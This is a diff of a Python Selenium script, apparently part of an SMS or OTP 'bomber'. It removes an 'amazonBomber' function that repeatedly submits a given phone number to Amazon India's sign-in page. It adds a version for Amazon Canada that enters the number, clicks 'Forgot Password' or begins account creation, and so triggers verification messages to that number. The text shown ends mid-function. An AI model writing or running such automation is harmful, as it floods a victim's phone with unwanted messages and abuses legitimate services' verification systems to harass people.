@@ -1,38 +1,65 @@
 import time
+from selenium import webdriver
+from selenium.webdriver.safari.options import Options
+from selenium.webdriver.common.by import By
+from selenium.webdriver.common.keys import Keys
+from selenium.webdriver.support.ui import WebDriverWait
+from selenium.webdriver.support import expected_conditions as EC
 
-# Amazon Bomber
-def amazonBomber(browser, phoneNumber, attempts=5, waitingTime=2):
-    for i in range(min(attempts, 5)):
-        try:
-            browser.get(
-                "https://www.amazon.in/ap/signin?ie=UTF8&openid.pape.max_auth_age=0&openid.return_to=https%3A%2F%2Fwww.amazon.in%2F%3Fref_%3Dnav_signin&openid.identity=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0%2Fidentifier_select&openid.assoc_handle=inflex&openid.ns.pape=http%3A%2F%2Fspecs.openid.net%2Fextensions%2Fpape%2F1.0&openid.mode=checkid_setup&_encoding=UTF8&openid.claimed_id=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0%2Fidentifier_select&openid.ns=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0&switch_account=signin&ignoreAuthState=1&disableLoginPrepopulate=1&ref_=ap_sw_aa"
-            )
 
-            # Waiting for the page to load
-            time.sleep(waitingTime)
+def run(browser, wait, phoneNumber):
+    browser.get(
+        "https://www.amazon.ca/ap/signin?openid.return_to=https%3A%2F%2Fwww.amazon.ca%2F%3Fref_%3Dnav_signin&openid.identity=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0%2Fidentifier_select&openid.assoc_handle=caflex&openid.mode=checkid_setup&openid.claimed_id=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0%2Fidentifier_select&openid.ns=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0"
+    )
 
-            # Selecting the input field
-            inPut = browser.find_element_by_id("ap_email")
-            inPut.send_keys(phoneNumber)
+    # Waiting for the page to load
+    time.sleep(2)
 
-            # Clicking the submit button
-            cLick = browser.find_element_by_xpath(
-                "//input[@type='submit' and @id='continue']"
-            )
-            cLick.click()
+    # Selecting the input field
+    username = wait.until(
+            EC.presence_of_element_located((By.ID, "ap_email_login"))
+        )
+    username.send_keys(phoneNumber)
 
-            # Waiting for the next page to load
-            time.sleep(waitingTime)
+    element = browser.find_element(
+        By.CSS_SELECTOR,
+        "#continue input[type='submit']"
+    )
 
-            # Selecting & clicking the submit button
-            cLick1 = browser.find_element_by_xpath(
-                "//input[@type='submit' and @id='continue']"
-            )
-            cLick1.click()
+    browser.execute_script("arguments[0].click();", element)
 
-        except:
-            print("Something went wrong in Amazon Bomber")
+    # Wait for navigation
+    WebDriverWait(browser, 20).until(
+        EC.staleness_of(element)
+    )
 
-        finally:
-            # Waiting so that one request completes
-            time.sleep(waitingTime)
+    print("Navigation completed!")
+    print("Current URL:", browser.current_url)
+
+    try:
+        element = browser.find_element(By.ID, "auth-fpp-link-bottom")
+        browser.execute_script("arguments[0].click();", element)
+        print("Clicked Forgot Password")
+
+        element = WebDriverWait(browser, 20).until(
+            EC.element_to_be_clickable((By.ID, "continue"))
+        )
+
+        browser.execute_script("arguments[0].click();", element)
+        print("Clicked Continue")
+
+    except:
+        element = WebDriverWait(browser, 20).until(
+            EC.element_to_be_clickable((
+                By.CSS_SELECTOR,
+                "input[aria-labelledby='intention-submit-button-announce']"
+            ))
+        )
+        browser.execute_script("arguments[0].click();", element)
+        print("Clicked alternative submit button")
+
+
+        fullname = wait.until(
+            EC.presence_of_element_located((By.ID, "ap_customer_name"))
+        )
+        fullname.send_keys("Kia")
